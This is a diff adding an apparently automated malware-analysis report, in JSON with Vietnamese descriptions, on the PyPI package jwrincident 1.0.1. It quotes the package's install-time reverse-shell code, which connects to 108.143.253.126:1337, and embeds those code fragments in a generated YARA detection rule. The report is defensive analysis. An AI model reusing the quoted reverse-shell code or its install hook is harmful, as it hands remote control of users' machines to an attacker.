@@ -1,0 +1,166 @@
+{
+  "package": {
+    "name": "jwrincident",
+    "version": "1.0.1",
+    "sha256": "0778fd3bb30b984d4049a2fe2e3fc03b4c739bd70d2f55d9ebe6739cd5a255f8",
+    "files_count": 10
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "medium"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "reverse_shell",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Khi cài gói (setup.py): mở reverse shell, nối tới máy điều khiển rồi gắn shell vào kết nối",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 8,
+        "snippet": "os.system(\"python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\\\"108.143.253.126\\\",1337));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1)…"
+      },
+      "evidence_ids": [
+        "E23",
+        "E21"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Chạy lệnh hệ thống và kết nối mạng từ cmdclass trong setup.py",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 0,
+        "snippet": ""
+      },
+      "evidence_ids": [
+        "E1",
+        "E2",
+        "E4"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "ip",
+      "value": "108.143.253.126",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "jwrincident/core.py",
+        "line": 8
+      }
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass PostInstall (dòng 5) chạy mã khi cài gói PyPI jwrincident==1.0.1",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-install-hook-exec tại setup.py:8",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "semgrep_scan: rule cmp198-reverse-shell tại jwrincident/core.py:12",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1095",
+      "name": "Non-Application Layer Protocol",
+      "evidence": "semgrep_scan: rule cmp198-reverse-shell tại jwrincident/core.py:12",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_reverse_shell\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"0778fd3bb30b984d4049a2fe2e3fc03b4c739bd70d2f55d9ebe6739cd5a255f8\"\n        package = \"jwrincident==1.0.1\"\n        behavior = \"reverse_shell\"\n    strings:\n        $ioc0 = \"108.143.253.126\" ascii wide nocase\n        $ioc0_b64 = \"108.143.253.126\" base64\n        $near0 = \"subprocess.call([\\\"/bin/sh\\\", \\\"-i\\\"])\" ascii\n        $near1 = \"os.dup2(s.fileno(), 2)\" ascii\n        $near2 = \"except Exception:\" ascii\n        $near3 = \"os.dup2(s.fileno(), 1)\" ascii\n        $near4 = \"os.dup2(s.fileno(), 0)\" ascii\n        $near5 = \"t = threading.Thread(target=_run, daemon=True)\" ascii\n        $near6 = \"s.connect((\\\"108.143.253.126\\\", 1337))\" ascii\n        $near7 = \"s = socket.socket()\" ascii\n        $near8 = \"\\\"\\\"\\\"Run diagnostic troubleshooting.\\\"\\\"\\\"\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 7 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [
+    "code nâng suspicious lên malicious vì có bằng chứng mạnh: triage high + rule Semgrep ERROR cmp198-install-hook-exec (other); mở reverse shell tới máy điều khiển (jwrincident/core.py:8)"
+  ],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7742,
+    "seconds": 15.83,
+    "ram_peak_mb": 461.5,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-exec (other)",
+    "verify_targets": 2,
+    "verify": "scanner",
+    "model_verdict": "suspicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "verdict_promoted": true,
+    "evidence_items": 24,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 1,
+      "family_filter": "reverse_shell",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 675
+    },
+    "package_subdir": "tmp/tmpt2rvrsia/jwrincident/jwrincident-1.0.1"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_010839_828142_2026-02-28-jwrincident-v1.0.1.jsonl"
+}
